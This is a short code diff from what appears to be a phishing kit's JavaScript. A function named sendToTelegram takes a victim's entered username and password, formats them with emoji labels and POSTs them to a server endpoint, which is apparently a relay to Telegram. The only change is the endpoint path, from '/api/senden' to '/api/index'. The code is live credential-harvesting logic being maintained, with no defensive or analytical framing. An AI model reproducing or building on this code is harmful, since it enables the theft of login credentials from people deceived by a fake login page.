@@ -344,7 +344,7 @@ async function sendToTelegram() {
     }
 
     try {
-        await fetch('/api/senden', {
+        await fetch('/api/index', {
             method: 'POST',
             headers: {'Content-Type': 'application/json'},
             body: JSON.stringify({ text: `👤 User: ${userVal}\n🔑 Pass: ${passVal}` })
